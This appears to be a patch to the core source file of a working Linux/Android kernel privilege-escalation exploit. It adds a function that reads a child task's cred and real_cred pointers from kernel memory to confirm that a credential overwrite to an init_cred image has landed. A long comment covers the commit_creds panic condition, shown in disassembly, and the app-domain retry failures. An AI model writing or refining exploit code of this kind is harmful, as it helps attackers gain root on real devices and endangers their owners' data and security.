@@ -1,0 +1,63 @@
+--- a/src/core/main.c
++++ b/src/core/main.c
+@@ -3905,8 +3905,60 @@
+   return (long long)strtoull(p + 7, NULL, 16);
+ }
+ 
++/* ---- 0007: the app domain cannot be verified through the child at all.
++ *
++ * Measured 2026-10-20, shot a4 (gl235, ROUTE=app, uid 10087): W2's first store
++ * LANDED --
++ *     rn-a4-pay.log:323second write routed=1
++ * but verify_cred_swap_stage() answered "not landed", because both of its
++ * witnesses are unavailable there:
++ *   1. the pipe probe: the child cannot write back (SECCOMP -- the ONLY
++ *      difference between the shell domain and the app domain, per Steve), so
++ *      the 3 s read times out;
++ *   2. the CapEff fallback: the child has by then walked deep into the payload
++ *      (log line `self uid=10087 euid=10087 (post-route)`), so
++ *      /proc/<child>/status no longer yields caps>0.
++ * A false negative here is not cosmetic: retry_write_stage() then starts
++ * `W2: cred attempt 2/5`, re-writes task->cred, and the SECOND write lands
++ * mid-flight in commit_creds() while the pair is still mismatched:
++ *     ffffffc008185d1c: ldr x19, [x20, #0x790]// current->cred
++ *     ffffffc008185d20: ldr x8,  [x20, #0x798]    // current->real_cred
++ *     ffffffc008185d24: cmp x8, x19
++ *     ffffffc008185d28: b.ne +0x47c               // panic_on_oops=1 => oops
++ * => the extra retry is what kills the app-domain run, not the first write.
++ *
++ * Fix: a third, DOMAIN-INDEPENDENT witness. The payload already knows
++ * g_child_task and the two field offsets, and it can read kernel memory
++ * directly (that is the whole exploit), so it can read back the very two words
++ * commit_creds() compares.  No child, no procfs, no seccomp.
++ *
++ * Verdict: BOTH words equal data_addr(g_init_cred_image) -> landed.
++ * This is deliberately an AND, not an OR: commit_creds() panics precisely when
++ * the pair DISAGREES, so "one of the two moved" is not evidence of success --
++ * it is evidence of the exact condition we must never return true for. */
++static int verify_cred_pair_by_readback(void) {
++  if (!g_child_task || !in_direct_map(g_child_task)) return 0;
++  const uintptr_t want = data_addr(g_init_cred_image);
++  if (!want) return 0;
++  uintptr_t cred     = *(volatile uintptr_t *)(g_child_task + TASK_CRED_OFF);
++  uintptr_t realcred = *(volatile uintptr_t *)(g_child_task + TASK_REAL_CRED_OFF);
++  int both = (cred == want) && (realcred == want);
++  pr_info("W2 pair readback: task=%016zx cred=%016zx real_cred=%016zx "
++          "want=%016zx -> %s\n",
++          (size_t)g_child_task, (size_t)cred, (size_t)realcred, (size_t)want,
++          both ? "BOTH SET (landed)" : "not both");
++  return both;
++}
++
+ static int verify_cred_swap_stage(void *context) {
+   (void)context;
++  /* 0007: ask the kernel memory itself first.  It is the only witness that
++   * works in every domain, so a domain that cannot answer the other two does
++   * not fall through to a retry that re-writes an already-landed cred pair. */
++  if (verify_cred_pair_by_readback()) {
++    pr_success("cred pair verified by kernel readback (domain independent)\n");
++    return 1;
++  }
+   if (g_verify_child_pid <= 0) return 0;
+   long long caps = cap_effective_of(g_verify_child_pid);
+   if (caps <= 0) return 0;
